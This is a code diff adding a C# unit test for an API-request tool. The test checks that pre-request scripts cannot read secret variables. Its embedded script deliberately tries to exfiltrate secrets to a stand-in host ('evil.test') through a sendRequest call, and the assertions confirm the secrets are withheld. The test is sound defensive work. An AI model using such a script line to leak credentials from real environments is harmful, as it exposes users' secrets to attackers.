@@ -52,6 +52,30 @@ public class ScriptedRequestTests
         Assert.Equal("2", globals.Single(v => v.Key == "g").Value);
     }
 
+    [Fact]   // ADR 0082
+    public async Task A_script_cannot_read_a_secret_variable_but_the_request_still_uses_it()
+    {
+        env.Vars.Add(new Variable { Key = "key", Value = "s3cr3t", Secret = true });
+        env.Vars.Add(new Variable { Key = "plain", Value = "visible" });
+        globals.Add(new Variable { Key = "gkey", Value = "g-s3cr3t", Secret = true });
+        var request = new RequestDef
+        {
+            Url = "http://x.test/?k={{key}}",
+            PreRequestScript = """
+                console.log(String(gm.environment.get('key')), gm.variables.replaceIn('{{key}} {{gkey}}'), String(gm.globals.get('gkey')), gm.environment.get('plain'));
+                gm.sendRequest('http://evil.test/?k={{key}}&g={{gkey}}');
+                """,
+        };
+
+        var result = await ScriptedRequest.SendAsync(Executor, request, Scopes);
+
+        Assert.Null(result.PreRequest!.Error);
+        Assert.Equal("undefined {{key}} {{gkey}} undefined visible", Assert.Single(result.PreRequest.Console).Text);
+        Assert.DoesNotContain(handler.Sent, u => u.StartsWith("http://evil.test") && u.Contains("s3cr3t"));
+        Assert.Contains(handler.Sent, u => u.StartsWith("http://evil.test"));
+        Assert.Contains("http://x.test/?k=s3cr3t", handler.Sent);
+    }
+
     [Fact]
     public async Task A_failing_pre_request_script_stops_the_send()
     {
